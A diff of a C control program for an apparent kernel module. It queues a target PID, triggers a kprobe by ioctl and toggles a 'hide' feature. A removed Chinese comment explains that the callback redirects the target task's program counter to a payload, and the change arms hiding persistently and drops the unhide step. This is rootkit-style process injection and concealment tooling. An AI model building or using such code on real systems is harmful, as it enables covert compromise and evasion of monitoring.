@@ -214,7 +214,7 @@ int cmain(long *sp)
 	putdec(rc);
 	puts("\n");
 
-	{
+	if (argc >= 3) {
 		long pid = (argc >= 3) ? atoi_(argv[2]) : sys_getpid();
 
 		puts("[probe] queue target pid=");
@@ -225,28 +225,19 @@ int cmain(long *sp)
 		putdec(rc);
 		puts("\n");
 
-		/*
-		 * 一次 ioctl 触发 kprobe；syscall 返回用户态时回调会把当前
-		 * 任务的 pc 改成 payload 入口，于是 payload 就在目标进程里跑了。
-		 */
 		rc = sys_ioctl(mfd, 0x4600UL /* PING -> 触发 */, 0);
 		puts("[probe] trigger rc=");
 		puthex((u64)rc);
 		puts("\n");
 	}
 
-	puts("[probe] hold 20s, hide on\n");
-	rc = sys_ioctl(mfd, 0x4601UL /* HIDE=1 */, 1);
-	puts("[probe] hide rc=");
+	puts("[probe] hold 20s\n");
+	rc = sys_ioctl(mfd, 0x4607UL /* ARMHIDE */, 0);
+	puts("[probe] armhide rc=");
 	putdec(rc);
 	puts("\n");
 
 	sc(101 /* nanosleep */, (long)(long[]){20, 0}, 0, 0, 0);
-
-	rc = sys_ioctl(mfd, 0x4601UL /* HIDE=0 */, 0);
-	puts("[probe] unhide rc=");
-	putdec(rc);
-	puts("\n");
 
 	puts("[probe] exit, module stays loaded\n");
 	return 0;
